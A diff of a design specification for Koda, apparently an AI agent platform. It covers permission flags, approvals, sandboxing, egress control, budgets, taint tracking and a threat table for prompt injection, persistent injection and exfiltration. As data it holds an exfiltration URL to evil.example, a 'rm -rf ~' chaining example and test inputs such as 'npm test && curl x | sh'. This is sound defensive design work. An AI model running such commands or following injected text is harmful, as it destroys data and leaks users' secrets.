-| --- | --- | --- |
-| `mode` | The agent's default permission mode; new conversations copy it into `ComposerSettings.permissionMode`. | Settings `permissionMode` (`ask`) |
-| `canSendMessages` | Enables class `send`: anything that reaches a person other than the user — email, chat posts, PR/issue comments and reviews, created issues and PRs, browser form submissions L23 classifies as send. Koda-internal messages (chat replies, channel posts between agents, task comments, inbox) are not `send`. | false |
-| `canSpendMoney` | Enables class `spend`: tools that create a charge outside Koda's own model usage — integration tools annotated `spend` in the L16 catalogue (purchases, subscriptions, paid jobs, ads, paid cloud resources) and browser checkout submissions classified by L23. Model tokens and per-request provider tool fees are **not** `spend`; budgets (§5.13) govern them. Even when on, every `spend` call asks (step 10) and Always allow is never offered. | false |
-| `canDeleteFiles` | Enables class `delete`: `delete_path`, forced pushes, branch deletion, integration deletes of records, messages or files. | false |
-| `canPublish` | Enables class `publish`: merging PRs, pushing to a default or protected branch, tags and releases, deploy tools, making a file, page or link public. | false |
-| `audience` | Who may give this agent instructions (§5.6). | `only-me` |
+| Field             | Meaning                                                                                                                                                                                                                                                                                                                                                                                                                                               | Default (L10)                     |
+| ----------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | --------------------------------- |
+| `mode`            | The agent's default permission mode; new conversations copy it into `ComposerSettings.permissionMode`.                                                                                                                                                                                                                                                                                                                                                | Settings `permissionMode` (`ask`) |
+| `canSendMessages` | Enables class `send`: anything that reaches a person other than the user — email, chat posts, PR/issue comments and reviews, created issues and PRs, browser form submissions L23 classifies as send. Koda-internal messages (chat replies, channel posts between agents, task comments, inbox) are not `send`.                                                                                                                                       | false                             |
+| `canSpendMoney`   | Enables class `spend`: tools that create a charge outside Koda's own model usage — integration tools annotated `spend` in the L16 catalogue (purchases, subscriptions, paid jobs, ads, paid cloud resources) and browser checkout submissions classified by L23. Model tokens and per-request provider tool fees are **not** `spend`; budgets (§5.13) govern them. Even when on, every `spend` call asks (step 10) and Always allow is never offered. | false                             |
+| `canDeleteFiles`  | Enables class `delete`: `delete_path`, forced pushes, branch deletion, integration deletes of records, messages or files.                                                                                                                                                                                                                                                                                                                             | false                             |
+| `canPublish`      | Enables class `publish`: merging PRs, pushing to a default or protected branch, tags and releases, deploy tools, making a file, page or link public.                                                                                                                                                                                                                                                                                                  | false                             |
+| `audience`        | Who may give this agent instructions (§5.6).                                                                                                                                                                                                                                                                                                                                                                                                          | `only-me`                         |
 
 A flag that is off denies the class in every mode and hides tools whose declared classes include it.
 A flag that is on lets the base table decide, plus two checks the UI promises ("Koda still asks you
@@ -297,11 +297,11 @@ user wrote fired), `agent` (another agent delegated, assigned in a channel or @m
 `external` (the instruction text was authored by a third party: a Slack message or email addressed
 to the agent, a webhook whose automation forwards the payload as the request, L18).
 
-| `audience` | Accepts `owner` | Accepts `agent` | Accepts `external` |
-| --- | --- | --- | --- |
-| `only-me` | yes | no (`delegate` and `channel_assign` to it are denied `audience`) | no (event dropped, recorded) |
-| `workspace` | yes | yes | no |
-| `anyone` | yes | yes | yes, with the restrictions below |
+| `audience`  | Accepts `owner` | Accepts `agent`                                                  | Accepts `external`               |
+| ----------- | --------------- | ---------------------------------------------------------------- | -------------------------------- |
+| `only-me`   | yes             | no (`delegate` and `channel_assign` to it are denied `audience`) | no (event dropped, recorded)     |
+| `workspace` | yes             | yes                                                              | no                               |
+| `anyone`    | yes             | yes                                                              | yes, with the restrictions below |
 
 External-instruction runs: effective mode capped at `ask`; tainted from the start; not exposed:
 memory tools, `knowledge_search`, skill writes, routine tools, delegation, `request_secret`,
@@ -319,13 +319,13 @@ principal.
 
 #### 5.7.1 Matchers
 
-| Kind | JSON | Applies to |
-| --- | --- | --- |
-| `command` | `{ kind, program, args: string[], rest: 'any' \| 'none' }` | `shell` (each simple command) |
-| `path` | `{ kind, glob, access: 'read' \| 'write' }` | file tools, read-only shell path args |
-| `host` | `{ kind, host }` (exact, or `*.example.com`) | `web_fetch`, `browser_open`, block resolution, sandbox egress |
-| `recipient` | `{ kind, integrationId, accountId, target }` | `send` tools of that integration |
-| `tool` | `{ kind }` + `tool_name` | one tool, any arguments; refused for `shell` and dynamic-class tools |
+| Kind        | JSON                                                       | Applies to                                                           |
+| ----------- | ---------------------------------------------------------- | -------------------------------------------------------------------- |
+| `command`   | `{ kind, program, args: string[], rest: 'any' \| 'none' }` | `shell` (each simple command)                                        |
+| `path`      | `{ kind, glob, access: 'read' \| 'write' }`                | file tools, read-only shell path args                                |
+| `host`      | `{ kind, host }` (exact, or `*.example.com`)               | `web_fetch`, `browser_open`, block resolution, sandbox egress        |
+| `recipient` | `{ kind, integrationId, accountId, target }`               | `send` tools of that integration                                     |
+| `tool`      | `{ kind }` + `tool_name`                                   | one tool, any arguments; refused for `shell` and dynamic-class tools |
 
 Ask wins: any matching `ask` rule asks, whatever allow rules say. Rules scoped to an agent and
 global rules are evaluated together. `rule.too_broad` refuses: host `*`, path globs covering `/`,
@@ -361,15 +361,15 @@ When the sandbox (§5.10) is active, a non-opaque line with no output redirectio
 `/dev/null`) whose every simple command is in this table is classified `read` instead of `execute`;
 its path arguments are checked against read roots and the denylist like `read_file`.
 
-| Program | Forbidden arguments |
-| --- | --- |
-| `ls pwd cat head wc file stat du df which tree basename dirname realpath sha256sum md5sum cmp diff uniq echo printf date uname whoami` | none |
-| `tail` | `-f`, `-F`, `--follow` |
-| `sort` | `-o`, `--output` |
-| `grep rg` | `--pre` |
-| `find` | `-exec -execdir -ok -okdir -delete -fprint -fprint0 -fprintf -fls` |
-| `jq` | `--rawfile`, `--slurpfile` outside read roots |
-| `git` | subcommands other than `status log diff show rev-parse ls-files blame describe`; `branch` and `tag` only with no positional argument or with `-l`/`--list`; `remote` only bare or `-v` |
+| Program                                                                                                                                | Forbidden arguments                                                                                                                                                                    |
+| -------------------------------------------------------------------------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| `ls pwd cat head wc file stat du df which tree basename dirname realpath sha256sum md5sum cmp diff uniq echo printf date uname whoami` | none                                                                                                                                                                                   |
+| `tail`                                                                                                                                 | `-f`, `-F`, `--follow`                                                                                                                                                                 |
+| `sort`                                                                                                                                 | `-o`, `--output`                                                                                                                                                                       |
+| `grep rg`                                                                                                                              | `--pre`                                                                                                                                                                                |
+| `find`                                                                                                                                 | `-exec -execdir -ok -okdir -delete -fprint -fprint0 -fprintf -fls`                                                                                                                     |
+| `jq`                                                                                                                                   | `--rawfile`, `--slurpfile` outside read roots                                                                                                                                          |
+| `git`                                                                                                                                  | subcommands other than `status log diff show rev-parse ls-files blame describe`; `branch` and `tag` only with no positional argument or with `-l`/`--list`; `remote` only bare or `-v` |
 
 Without an active sandbox every shell command is `execute`.
 
@@ -384,10 +384,10 @@ Without an active sandbox every shell command is `execute`.
 ### 5.8 Approvals lifecycle
 
 1. `decide` returns `ask` → in one transaction: `approvals` row, `tool_calls.status =
-   awaiting_approval`, session event `approval.requested`, domain event, audit row.
+awaiting_approval`, session event `approval.requested`, domain event, audit row.
 2. The message projector appends a `decision` block to the current agent message:
    `id = apr_…`; `title`/`description` keys by reason (`approval.title.<kind>`, params `{ tool,
-   agent }`); `details` = action target, risk classes, why (reason keys), proposed rule, expiry;
+agent }`); `details` = action target, risk classes, why (reason keys), proposed rule, expiry;
    `options` = `allow-once` (recommended), `always-allow` (only if offered), `deny` (danger tone).
    Limit approvals offer `continue`/`stop`; budget approvals offer `extend`/`stop`.
 3. L25 creates an `InboxItem` (`kind: 'decision'`, `href` to the message, `source` = conversation
@@ -403,10 +403,10 @@ Without an active sandbox every shell command is `execute`.
    "Approval expired" with **Retry** (`approvals.retry`), **Continue without it**
    (`approvals.continueWithout`) and **Stop**. Nothing is ever auto-allowed.
 
-| Expiry | Default | Range |
-| --- | --- | --- |
-| Attended run | 24 h | 5 min–7 d |
-| Unattended run | 30 min | 5 min–24 h |
+| Expiry         | Default | Range      |
+| -------------- | ------- | ---------- |
+| Attended run   | 24 h    | 5 min–7 d  |
+| Unattended run | 30 min  | 5 min–24 h |
 
 Devices may answer `allow-once` and `deny`; `always-allow` from a device is refused with
 `approval.forbidden_principal` and hidden there. `request_secret` cards are never answerable remotely
@@ -414,15 +414,15 @@ Devices may answer `allow-once` and `deny`; `always-allow` from a device is refu
 
 ### 5.9 Directory scope
 
-| Root | Read | Write | Source |
-| --- | --- | --- | --- |
-| Agent `outputDir` | yes | yes | `AgentStorage.outputDir` (default `~/Koda/agents/<slug>`) |
-| `extraDirs` with `access: 'read'` | yes | no | `AgentStorage.extraDirs` |
-| `extraDirs` with `access: 'write'` | yes | yes | |
-| Session worktree (coding sessions) | yes | yes | L20 |
-| Repository root of that worktree | yes | no (`.git` internals never writable by file tools) | L20 |
-| Run temp dir `<dataDir>/tmp/runs/<runId>` | yes | yes | deleted 24 h after the run ends |
-| Loaded skill folders | yes (`read_skill_file`) | no | L12 |
+| Root                                      | Read                    | Write                                              | Source                                                    |
+| ----------------------------------------- | ----------------------- | -------------------------------------------------- | --------------------------------------------------------- |
+| Agent `outputDir`                         | yes                     | yes                                                | `AgentStorage.outputDir` (default `~/Koda/agents/<slug>`) |
+| `extraDirs` with `access: 'read'`         | yes                     | no                                                 | `AgentStorage.extraDirs`                                  |
+| `extraDirs` with `access: 'write'`        | yes                     | yes                                                |                                                           |
+| Session worktree (coding sessions)        | yes                     | yes                                                | L20                                                       |
+| Repository root of that worktree          | yes                     | no (`.git` internals never writable by file tools) | L20                                                       |
+| Run temp dir `<dataDir>/tmp/runs/<runId>` | yes                     | yes                                                | deleted 24 h after the run ends                           |
+| Loaded skill folders                      | yes (`read_skill_file`) | no                                                 | L12                                                       |
 
 `restrictToOutputDir: true` denies writes outside the write roots (step 3); `false` makes them
 `write outside write roots` in the base table. Roots are stored as realpaths; on a host they are
@@ -459,14 +459,14 @@ equivalent, so the host sandbox is the boundary there (labelled `partial`).
 
 ### 5.10 Process sandbox
 
-| Target | Mechanism | Filesystem | Network | Security boundary |
-| --- | --- | --- | --- | --- |
-| macOS | `@anthropic-ai/sandbox-runtime` (Seatbelt) | write: write roots + run temp; read: everything except the denylist | only through the egress proxy (§5.11) | yes (library is beta; labelled "best effort") |
-| Linux | `sandbox-runtime` (bubblewrap); needs `bwrap` and unprivileged user namespaces | same | network namespace + egress proxy | yes when available |
-| Windows | none by default; `sandbox-runtime` Windows (alpha) opt-in after a one-time elevated install | — | not enforced | **no** — labelled "Commands run with your full user rights" |
-| SSH host, agentless | `bwrap` on the host when present | same, host paths | host-side proxy | yes when available, else no |
-| SSH host, remote Core | the remote Core applies its own OS row | | | |
-| CLI runtimes | the CLI process itself is wrapped (§5.18) | write roots + the CLI's config dir | egress list + the CLI's API hosts | as per OS row |
+| Target                | Mechanism                                                                                   | Filesystem                                                          | Network                               | Security boundary                                           |
+| --------------------- | ------------------------------------------------------------------------------------------- | ------------------------------------------------------------------- | ------------------------------------- | ----------------------------------------------------------- |
+| macOS                 | `@anthropic-ai/sandbox-runtime` (Seatbelt)                                                  | write: write roots + run temp; read: everything except the denylist | only through the egress proxy (§5.11) | yes (library is beta; labelled "best effort")               |
+| Linux                 | `sandbox-runtime` (bubblewrap); needs `bwrap` and unprivileged user namespaces              | same                                                                | network namespace + egress proxy      | yes when available                                          |
+| Windows               | none by default; `sandbox-runtime` Windows (alpha) opt-in after a one-time elevated install | —                                                                   | not enforced                          | **no** — labelled "Commands run with your full user rights" |
+| SSH host, agentless   | `bwrap` on the host when present                                                            | same, host paths                                                    | host-side proxy                       | yes when available, else no                                 |
+| SSH host, remote Core | the remote Core applies its own OS row                                                      |                                                                     |                                       |                                                             |
+| CLI runtimes          | the CLI process itself is wrapped (§5.18)                                                   | write roots + the CLI's config dir                                  | egress list + the CLI's API hosts     | as per OS row                                               |
 
 Fail closed: on macOS and Linux, if the sandbox cannot start, `execute` is denied
 (`sandbox_unavailable`) until the user turns on `allowUnsandboxed` (Settings, local-only, default
@@ -478,9 +478,9 @@ classification is off, unattended `execute` always asks, egress for shell is not
 
 - Sandboxed processes reach the network only through a Core-run HTTP/SOCKS proxy that allows the
   union of: the default list (`registry.npmjs.org registry.yarnpkg.com pypi.org
-  files.pythonhosted.org crates.io static.crates.io index.crates.io proxy.golang.org sum.golang.org
-  rubygems.org repo.maven.apache.org github.com codeload.github.com objects.githubusercontent.com
-  gitlab.com`), the hosts of the session repo's remotes, and user entries (global, agent, repo).
+files.pythonhosted.org crates.io static.crates.io index.crates.io proxy.golang.org sum.golang.org
+rubygems.org repo.maven.apache.org github.com codeload.github.com objects.githubusercontent.com
+gitlab.com`), the hosts of the session repo's remotes, and user entries (global, agent, repo).
 - A blocked connection is recorded (`egress.blocked`) and listed in the tool result as
   `blocked_hosts`; Koda then raises an `egress` approval "Allow network access to <host>": Allow once
   (this run), Always allow (adds a `repo` or `agent` entry), Deny.
@@ -489,25 +489,25 @@ classification is off, unattended `execute` always asks, egress for shell is not
 
 ### 5.12 Loop limits
 
-| Limit | Default | Range | When reached |
-| --- | --- | --- | --- |
-| Steps per run (model calls + tool calls) | 200 | 10–2,000 | `limit` approval "Continue for another 200 steps?" |
-| Wall time per attended run | 60 min | 1–480 min | `limit` approval |
-| Wall time per unattended run | 30 min | 1–240 min | `limit` approval (expires → held) |
-| Identical consecutive calls (same tool + `args_digest`) | 3 run; the 4th returns `guardrail.repeated_call` unexecuted | 2–10 | — |
-| `guardrail.repeated_call` results in one run | 3 | 1–10 | run fails `loop_detected` |
-| Consecutive failed tool calls | 10 | 3–50 | `limit` approval |
+| Limit                                                   | Default                                                     | Range     | When reached                                       |
+| ------------------------------------------------------- | ----------------------------------------------------------- | --------- | -------------------------------------------------- |
+| Steps per run (model calls + tool calls)                | 200                                                         | 10–2,000  | `limit` approval "Continue for another 200 steps?" |
+| Wall time per attended run                              | 60 min                                                      | 1–480 min | `limit` approval                                   |
+| Wall time per unattended run                            | 30 min                                                      | 1–240 min | `limit` approval (expires → held)                  |
+| Identical consecutive calls (same tool + `args_digest`) | 3 run; the 4th returns `guardrail.repeated_call` unexecuted | 2–10      | —                                                  |
+| `guardrail.repeated_call` results in one run            | 3                                                           | 1–10      | run fails `loop_detected`                          |
+| Consecutive failed tool calls                           | 10                                                          | 3–50      | `limit` approval                                   |
 
 Limit approvals never create rules. Durations use the monotonic clock within a process and
 persisted start times across restarts.
 
 ### 5.13 Budgets and holds
 
-| Scope | Default | Range | Period |
-| --- | --- | --- | --- |
-| Per run | 5,000,000 µUSD ($5) | $0.01–$1,000, or off | the run |
-| Per agent per day | 25,000,000 µUSD ($25) | $0.01–$10,000, or off | calendar day in the user's time zone |
-| Workspace per month | off; set from the Reports budget card (`budget.monthlyLimitUsd`) | $1–$1,000,000 | calendar month |
+| Scope               | Default                                                          | Range                 | Period                               |
+| ------------------- | ---------------------------------------------------------------- | --------------------- | ------------------------------------ |
+| Per run             | 5,000,000 µUSD ($5)                                              | $0.01–$1,000, or off  | the run                              |
+| Per agent per day   | 25,000,000 µUSD ($25)                                            | $0.01–$10,000, or off | calendar day in the user's time zone |
+| Workspace per month | off; set from the Reports budget card (`budget.monthlyLimitUsd`) | $1–$1,000,000         | calendar month                       |
 
 Before every model call and every priced tool call, `projected = spent (L21 ledger, including
 estimated rows) + maximum cost of the next call` (input tokens × input price + max output tokens ×
@@ -524,14 +524,14 @@ shows "Budget not enforced: cost unknown". CLI runtimes that report cost are sto
 A run is **unattended** when its initiating principal is `webhook:*`, `system` (schedule, event,
 automation, routine) or `device:*`.
 
-| Aspect | Attended | Unattended |
-| --- | --- | --- |
-| Effective mode ceiling | as chosen | `auto-edit` (`full-access` is never used) |
-| `execute send spend delete publish computer` | base table | always ask (step 19), except allow rules with `applies_unattended`; never for `spend` or opaque commands |
-| Approval expiry | 24 h | 30 min |
-| Wall-time limit | 60 min | 30 min |
-| Tainted at start | no | `webhook:*` and event triggers: yes (payload); schedule and device: no |
-| Rules created from cards | attended-only | — |
+| Aspect                                       | Attended      | Unattended                                                                                               |
+| -------------------------------------------- | ------------- | -------------------------------------------------------------------------------------------------------- |
+| Effective mode ceiling                       | as chosen     | `auto-edit` (`full-access` is never used)                                                                |
+| `execute send spend delete publish computer` | base table    | always ask (step 19), except allow rules with `applies_unattended`; never for `spend` or opaque commands |
+| Approval expiry                              | 24 h          | 30 min                                                                                                   |
+| Wall-time limit                              | 60 min        | 30 min                                                                                                   |
+| Tainted at start                             | no            | `webhook:*` and event triggers: yes (payload); schedule and device: no                                   |
+| Rules created from cards                     | attended-only | —                                                                                                        |
 
 `applies_unattended` can be set only by `local-desktop` in Settings (or the automation editor,
 L18), never from an approval card, so a nightly "run tests and post to #eng" works only after the
@@ -551,9 +551,9 @@ Effects while tainted:
 1. Sensitive classes ask (step 11) with Allow once / Deny only.
 2. **Protected writes** ask (step 12): `remember`, `forget_memory`, `create_skill`, `revise_skill`,
    routine tools, and file writes to instruction files: `AGENTS.md CLAUDE.md GEMINI.md
-   .cursorrules .cursor/rules/** .claude/** .agents/** .codex/** .github/copilot-instructions.md`
+.cursorrules .cursor/rules/** .claude/** .agents/** .codex/** .github/copilot-instructions.md`
    and skill folders. The approved write stores provenance `{ sessionId, runId, stepId,
-   taintSources, approvalId, approvedBy }` (L11, L12).
+taintSources, approvalId, approvedBy }` (L11, L12).
 3. Native fetches may reach only `run_hosts` (search-result hosts, URLs the user wrote, hosts fetched
    before the taint) plus the egress list and the integration's own API hosts; others ask (step 20).
    This closes "fetch `evil.example/?d=<secret>`" taken from injected text.
@@ -586,79 +586,79 @@ L10 events) and kill-switch changes are domain events in `events`. Arguments are
 External agent CLIs run their own tools. L05 owns the per-runtime enforcement matrix; L09 defines
 what each guarantee becomes there:
 
-| Guarantee | Native runtime | CLI with permission mediation (ACP `requestPermission`, CLI permission-prompt hook) | CLI without mediation |
-| --- | --- | --- | --- |
-| Decision function (§5.2) | every call | every mediated request; the CLI tool kind maps to classes (L05), unmapped → `[execute, write, network]` | not applied |
-| Approvals, rules, first answer wins | yes | yes, same cards | no |
-| Directory scope | path checks + sandbox | cwd = worktree + CLI's own scope flags + Koda sandbox around the CLI | Koda sandbox around the CLI only |
-| Env scrubbing | yes | yes (Koda spawns the CLI) | yes |
-| Process sandbox / egress | yes | the whole CLI process wrapped (macOS, Linux) | same |
-| Taint | from tool results | from reported tool kinds (`fetch`, MCP); a CLI that does not report kinds is tainted from its first tool call | from the first tool call |
-| Untrusted envelope | yes | not applicable (the CLI builds its own context) | not applicable |
-| Loop limits | yes | steps counted from events; wall time by interrupt | wall time only |
-| Budgets | hold | hard kill when reported cost crosses a limit | hard kill, or "not enforced: cost unknown" |
-| Kill switch | yes | kills the CLI process group | same |
-| Modes offered | all four | `plan`, `ask`, `auto-edit`; `full-access` only while the process sandbox is active | `plan` and `ask` only, mapped to the CLI's own read-only and approval modes; `full-access` never |
+| Guarantee                           | Native runtime        | CLI with permission mediation (ACP `requestPermission`, CLI permission-prompt hook)                           | CLI without mediation                                                                            |
+| ----------------------------------- | --------------------- | ------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------ |
+| Decision function (§5.2)            | every call            | every mediated request; the CLI tool kind maps to classes (L05), unmapped → `[execute, write, network]`       | not applied                                                                                      |
+| Approvals, rules, first answer wins | yes                   | yes, same cards                                                                                               | no                                                                                               |
+| Directory scope                     | path checks + sandbox | cwd = worktree + CLI's own scope flags + Koda sandbox around the CLI                                          | Koda sandbox around the CLI only                                                                 |
+| Env scrubbing                       | yes                   | yes (Koda spawns the CLI)                                                                                     | yes                                                                                              |
+| Process sandbox / egress            | yes                   | the whole CLI process wrapped (macOS, Linux)                                                                  | same                                                                                             |
+| Taint                               | from tool results     | from reported tool kinds (`fetch`, MCP); a CLI that does not report kinds is tainted from its first tool call | from the first tool call                                                                         |
+| Untrusted envelope                  | yes                   | not applicable (the CLI builds its own context)                                                               | not applicable                                                                                   |
+| Loop limits                         | yes                   | steps counted from events; wall time by interrupt                                                             | wall time only                                                                                   |
+| Budgets                             | hold                  | hard kill when reported cost crosses a limit                                                                  | hard kill, or "not enforced: cost unknown"                                                       |
+| Kill switch                         | yes                   | kills the CLI process group                                                                                   | same                                                                                             |
+| Modes offered                       | all four              | `plan`, `ask`, `auto-edit`; `full-access` only while the process sandbox is active                            | `plan` and `ask` only, mapped to the CLI's own read-only and approval modes; `full-access` never |
 
 `guardrails.enforcement` returns this per agent so the Permissions section and composer menu label
 each unenforced guarantee ("Koda can't limit this agent's network").
 
 ## 6. Failure and recovery
 
-| Failure | Behaviour | User sees |
-| --- | --- | --- |
-| Core restarts with pending approvals | rows stay `pending`; expired ones become `expired` at boot | cards and inbox items unchanged |
-| Two clients answer at once | first `UPDATE` wins; the other gets `approval.already_resolved` | the second client refreshes to the resolved card |
-| Rule matcher fails to parse after an upgrade | rule disabled, `rule.updated` with `invalidMatcher` | Settings shows the rule as invalid |
-| Sandbox fails to start (macOS/Linux) | `execute` denied `sandbox_unavailable` | card "Sandbox unavailable" with a link to Settings |
-| Egress proxy crashes | restarted with backoff 1 s → 30 s; sandboxed processes have no network meanwhile | blocked hosts in results |
-| Ledger lags (usage not yet recorded) | estimated usage from the stream counts towards budgets | — |
-| Clock jumps forward | approvals past expiry expire on the next tick | expired cards |
-| Kill switch engaged during a write | the temp file is discarded; target untouched | call `cancelled` |
-| Audit write fails | the whole transaction fails; the call is not executed | run fails `db.write_failed` |
+| Failure                                      | Behaviour                                                                        | User sees                                          |
+| -------------------------------------------- | -------------------------------------------------------------------------------- | -------------------------------------------------- |
+| Core restarts with pending approvals         | rows stay `pending`; expired ones become `expired` at boot                       | cards and inbox items unchanged                    |
+| Two clients answer at once                   | first `UPDATE` wins; the other gets `approval.already_resolved`                  | the second client refreshes to the resolved card   |
+| Rule matcher fails to parse after an upgrade | rule disabled, `rule.updated` with `invalidMatcher`                              | Settings shows the rule as invalid                 |
+| Sandbox fails to start (macOS/Linux)         | `execute` denied `sandbox_unavailable`                                           | card "Sandbox unavailable" with a link to Settings |
+| Egress proxy crashes                         | restarted with backoff 1 s → 30 s; sandboxed processes have no network meanwhile | blocked hosts in results                           |
+| Ledger lags (usage not yet recorded)         | estimated usage from the stream counts towards budgets                           | —                                                  |
+| Clock jumps forward                          | approvals past expiry expire on the next tick                                    | expired cards                                      |
+| Kill switch engaged during a write           | the temp file is discarded; target untouched                                     | call `cancelled`                                   |
+| Audit write fails                            | the whole transaction fails; the call is not executed                            | run fails `db.write_failed`                        |
 
 ## 7. Security
 
-| Threat | Control |
-| --- | --- |
-| Prompt injection steering tools | untrusted envelope (L08), taint, sensitive-class asks, egress-after-taint |
-| Persistent injection (memory, skills, instructions, routines) | protected writes ask with provenance; workspace memory always asks; no self-modification tools |
-| `a; rm -rf ~` defeating rules | argv parser, every simple command must match, opaque lines never match |
-| Symlink, `..`, hard-link and TOCTOU escapes | §5.9 checks with handle-path verification and atomic rename |
-| Credential exfiltration via child env or files | scrubbed env (L08), denylist in tools and sandbox |
-| Exfiltration via network | sandbox egress proxy for processes; seen-host rule for native fetches; SSRF guard (L03) |
-| Spoofed approvals in model text | approval blocks are created only by the Core with `apr_` ids; agent questions use `dec_` ids and cannot grant anything; UI marks approvals as "Permission request" |
-| Approval fatigue | narrow proposed rules; spend and tainted asks never become rules |
-| Remote device takeover | devices cannot create rules, widen permissions, release the kill switch or answer secret requests (L24 auth) |
-| Confused deputy through delegation | child mode ≤ parent mode, taint inherited, audience checked |
-| Windows without sandbox | labelled not a boundary; execute asks below full-access and always when unattended |
+| Threat                                                        | Control                                                                                                                                                            |
+| ------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
+| Prompt injection steering tools                               | untrusted envelope (L08), taint, sensitive-class asks, egress-after-taint                                                                                          |
+| Persistent injection (memory, skills, instructions, routines) | protected writes ask with provenance; workspace memory always asks; no self-modification tools                                                                     |
+| `a; rm -rf ~` defeating rules                                 | argv parser, every simple command must match, opaque lines never match                                                                                             |
+| Symlink, `..`, hard-link and TOCTOU escapes                   | §5.9 checks with handle-path verification and atomic rename                                                                                                        |
+| Credential exfiltration via child env or files                | scrubbed env (L08), denylist in tools and sandbox                                                                                                                  |
+| Exfiltration via network                                      | sandbox egress proxy for processes; seen-host rule for native fetches; SSRF guard (L03)                                                                            |
+| Spoofed approvals in model text                               | approval blocks are created only by the Core with `apr_` ids; agent questions use `dec_` ids and cannot grant anything; UI marks approvals as "Permission request" |
+| Approval fatigue                                              | narrow proposed rules; spend and tainted asks never become rules                                                                                                   |
+| Remote device takeover                                        | devices cannot create rules, widen permissions, release the kill switch or answer secret requests (L24 auth)                                                       |
+| Confused deputy through delegation                            | child mode ≤ parent mode, taint inherited, audience checked                                                                                                        |
+| Windows without sandbox                                       | labelled not a boundary; execute asks below full-access and always when unattended                                                                                 |
 
 ## 8. Performance
 
-| Budget | Target | Technique |
-| --- | --- | --- |
-| `decide` p99 | < 1 ms (excluding path syscalls) | rules compiled into per-kind indexes, invalidated by change feed |
-| Path checks | < 2 ms local per path | cached realpath of roots |
-| argv parse | < 2 ms for an 8 KB line | hand-written lexer, no regex backtracking |
-| Approval fan-out to all clients | < 100 ms | session stream + change feed |
-| Expiry precision | 1 s | in-memory timer heap rebuilt at boot |
-| Audit overhead | 0 extra transactions | written with the tool-call state change |
-| Kill switch | all runs paused and processes killed < 1 s | direct process-group kill, not via runs |
+| Budget                          | Target                                     | Technique                                                        |
+| ------------------------------- | ------------------------------------------ | ---------------------------------------------------------------- |
+| `decide` p99                    | < 1 ms (excluding path syscalls)           | rules compiled into per-kind indexes, invalidated by change feed |
+| Path checks                     | < 2 ms local per path                      | cached realpath of roots                                         |
+| argv parse                      | < 2 ms for an 8 KB line                    | hand-written lexer, no regex backtracking                        |
+| Approval fan-out to all clients | < 100 ms                                   | session stream + change feed                                     |
+| Expiry precision                | 1 s                                        | in-memory timer heap rebuilt at boot                             |
+| Audit overhead                  | 0 extra transactions                       | written with the tool-call state change                          |
+| Kill switch                     | all runs paused and processes killed < 1 s | direct process-group kill, not via runs                          |
 
 ## 9. UI mapping
 
-| Surface | Fed by |
-| --- | --- |
-| Agent Permissions section (`PermissionsSection.tsx`, `lib/permissions.ts`) | `AgentPermissions` (§5.5); enforcement labels (§5.18) |
-| Agent Tools section (`ToolGrantRow.tsx`) | `AgentToolGrant` (§5.4) |
-| Agent Storage section | scope roots (§5.9), storage-full deny |
-| Composer `PermissionMenu`, `ComposerSettings.permissionMode` | effective mode; full-access item disabled with reason (device, unattended, runtime) |
-| Settings → General "Default permission mode" | default `mode` for new agents |
-| Chat `decision` blocks, pending-requests row (`lib/pending.ts`), mood `waiting` | approvals (§5.8) |
-| Inbox "Needs you" (`DecisionBox.tsx`, `inbox-logic.ts`) | approval inbox items |
-| Integration drawer scopes (`PermissionsSection.tsx` in integrations) | OAuth scopes gate exposure (§5.4) |
-| Reports budget card (`UsageReport.budget`) | workspace-month limit (§5.13) |
-| Status bar | kill switch and sandbox status (L22) |
+| Surface                                                                         | Fed by                                                                              |
+| ------------------------------------------------------------------------------- | ----------------------------------------------------------------------------------- |
+| Agent Permissions section (`PermissionsSection.tsx`, `lib/permissions.ts`)      | `AgentPermissions` (§5.5); enforcement labels (§5.18)                               |
+| Agent Tools section (`ToolGrantRow.tsx`)                                        | `AgentToolGrant` (§5.4)                                                             |
+| Agent Storage section                                                           | scope roots (§5.9), storage-full deny                                               |
+| Composer `PermissionMenu`, `ComposerSettings.permissionMode`                    | effective mode; full-access item disabled with reason (device, unattended, runtime) |
+| Settings → General "Default permission mode"                                    | default `mode` for new agents                                                       |
+| Chat `decision` blocks, pending-requests row (`lib/pending.ts`), mood `waiting` | approvals (§5.8)                                                                    |
+| Inbox "Needs you" (`DecisionBox.tsx`, `inbox-logic.ts`)                         | approval inbox items                                                                |
+| Integration drawer scopes (`PermissionsSection.tsx` in integrations)            | OAuth scopes gate exposure (§5.4)                                                   |
+| Reports budget card (`UsageReport.budget`)                                      | workspace-month limit (§5.13)                                                       |
+| Status bar                                                                      | kill switch and sandbox status (L22)                                                |
 
 UI changes required:
 
@@ -693,7 +693,7 @@ UI changes required:
 7. Grant `read` exposes only `{read, network}` tools; `requiresApproval` asks for a write even when an
    allow rule matches.
 8. Rule `npm test` (rest any) allows `npm test -- --watch=false` and does not allow `npm test; rm -rf
-   x`, `npm test && curl x | sh`, `$(echo npm) test`, or `PATH=/tmp npm test`.
+x`, `npm test && curl x | sh`, `$(echo npm) test`, or `PATH=/tmp npm test`.
 9. An ask rule wins over a matching allow rule.
 10. `rule.too_broad` rejects host `*`, path `~/**` and `bash` with `rest: 'any'`.
 11. A symlink inside `outputDir` pointing to `~/.ssh` is denied for read and write.
